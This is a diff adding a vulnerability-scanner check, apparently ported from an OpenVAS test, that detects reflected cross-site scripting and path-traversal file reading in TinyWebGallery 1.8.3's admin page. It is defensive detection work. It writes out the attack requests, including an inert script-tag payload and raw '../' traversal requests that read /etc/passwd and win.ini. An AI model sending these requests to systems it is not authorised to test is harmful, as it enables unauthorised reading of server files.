@@ -1,0 +1,189 @@
+# TinyWebGallery 1.8.3 admin/index.php reflected cross-site scripting and local file inclusion (no CVE, BID 46086)
+#
+# admin/index.php of TinyWebGallery 1.8.3 prints the dir parameter back into the page without encoding it, and the item
+# parameter of action=edit reads any local file (path traversal).
+#
+# Detection (read-only, QoD 75): per install folder (web root, /twg, /tinywebgallery, /gallery, /twg183) the home
+# page must name TinyWebGallery. Then
+#   - XSS: GET admin/index.php?dir=<script>noctis<random></script> must answer 200 and carry the tag back verbatim,
+#     unencoded; the same payload sent to a random absent page of the folder must not come back (rules out echo
+#     servers). The script is inert (it holds only a random token).
+#   - file read: GET admin/index.php?action=edit&item=../../…/etc/passwd (and windows/win.ini) must return a system
+#     file signature ("root:…:0:0", "[fonts]"); the request goes out raw so the "../" sequence is sent as written, and
+#     a random absent file name must not return the signature.
+# Each weakness is reported on its own. Nothing is written to the target.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_tinyWebGallery_46086.nasl (GPL-2.0-only), which only compared the
+# version with 1.8.3. Improvement over the NVT: both weaknesses are exercised, with absent-page / absent-file controls.
+uid: 9c4e1b73-0a85-4d2f-b6e8-3f7a52d1c094
+name: "TinyWebGallery admin/index.php cross-site scripting and local file inclusion"
+description: |
+  Detects TinyWebGallery 1.8.3, whose admin/index.php prints the dir parameter back without encoding it (cross-site
+  scripting) and reads any local file through the item parameter of action=edit (local file inclusion).
+
+  Under the web root and the usual gallery folders, the check first recognises TinyWebGallery on its home page. It
+  then sends an inert script tag holding a random token in the dir parameter and reports the page when the tag comes
+  back unencoded while the same payload sent to an absent page does not; and it requests action=edit with an item that
+  climbs out of the folder to /etc/passwd (then windows/win.ini) and reports the page when the signature of the file
+  is returned while a random absent file does not return it. Each weakness is reported separately and nothing is
+  written to the target.
+cves: []
+cvss: 5.0
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [tinywebgallery, gallery, xss, lfi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "http://www.securityfocus.com/bid/46086"
+
+steps:
+  - id: gen
+    action: script
+    store_as: q
+    code: |
+      #{ tok: "noctis" + rand_hex(6), name: "noctis" + rand_hex(6) }
+
+  - id: init-dir
+    action: set_var
+    var_name: seen
+    var_value: false
+    loop:
+      var: dir
+      over: ["", "/twg", "/tinywebgallery", "/gallery", "/twg183"]
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+
+  - id: init-xss
+    action: set_var
+    var_name: xss
+    var_value: {status: 0, body: ""}
+
+  - id: init-xctl
+    action: set_var
+    var_name: xctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-fctl
+    action: set_var
+    var_name: fctl
+    var_value: {connected: false, banner: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: home
+
+  - id: gate
+    action: script
+    store_as: twg
+    code: |
+      home.status == 200 && type_of(home.body) == "string" && ereg("(?i)TinyWebGallery", home.body)
+
+  - id: xss-probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/admin/index.php?dir=%3Cscript%3E{{q.tok}}%3C/script%3E"
+    condition: "twg"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: xss
+
+  - id: xss-control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/admin/{{q.name}}.php?dir=%3Cscript%3E{{q.tok}}%3C/script%3E"
+    condition: "twg && xss.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: xctl
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/admin/index.php?action=edit&item=../../../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "twg"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: read-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/admin/index.php?action=edit&item=../../../../../../../../../../../../../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "twg"
+    timeout_secs: 10
+    store_as: wi
+
+  - id: file-control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/admin/index.php?action=edit&item=../../../../../../../../../../../../../tmp/{{q.name}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "twg && (pw.connected || wi.connected)"
+    timeout_secs: 10
+    store_as: fctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let sig = |s| ereg("root:.*:0:0:", s) || ereg("(?i)\\[fonts\\]", s);
+      let xb = if type_of(xss.body) == "string" { xss.body } else { "" };
+      let xc = if type_of(xctl.body) == "string" { xctl.body } else { "" };
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(fctl.banner) == "string" { fctl.banner } else { "" };
+      let xss_ok = twg && xss.status == 200 && xctl.status > 0 && xb.contains("<script>" + q.tok + "</script>") && !xc.contains("<script>" + q.tok);
+      let lfi_ok = twg && fctl.connected && ereg("^HTTP/1\\.[01] ", c) && (sig.call(p) || sig.call(w)) && !sig.call(c);
+      #{ xss: xss_ok, lfi: lfi_ok }
+
+  - id: report-xss
+    action: match
+    source: v.xss
+    pattern: "^true$"
+    condition: "v.xss"
+    on_match:
+      finding:
+        title: "TinyWebGallery admin/index.php reflected cross-site scripting"
+        description: "admin/index.php?dir= on port {{port}} (folder '{{dir}}') returned the dir value as a script tag unencoded, while the same payload sent to an absent page did not come back: the page reflects its dir parameter without encoding."
+        remediation: "Update TinyWebGallery to a release that encodes the admin parameters, and restrict the admin folder to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/admin/index.php?dir= with an inert script tag returned it unencoded on port {{port}}; an absent page did not reflect it"
+
+  - id: report-lfi
+    action: match
+    source: v.lfi
+    pattern: "^true$"
+    condition: "v.lfi"
+    on_match:
+      finding:
+        title: "TinyWebGallery admin/index.php local file inclusion"
+        description: "action=edit with a traversal item on port {{port}} (folder '{{dir}}') returned a system file (its signature came back), while a file that does not exist did not: anyone can read local files of the web server with it."
+        remediation: "Update TinyWebGallery to a release that validates the item parameter, and restrict the admin folder to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/admin/index.php?action=edit&item=../…/etc/passwd returned a system file signature on port {{port}}; a random file did not"
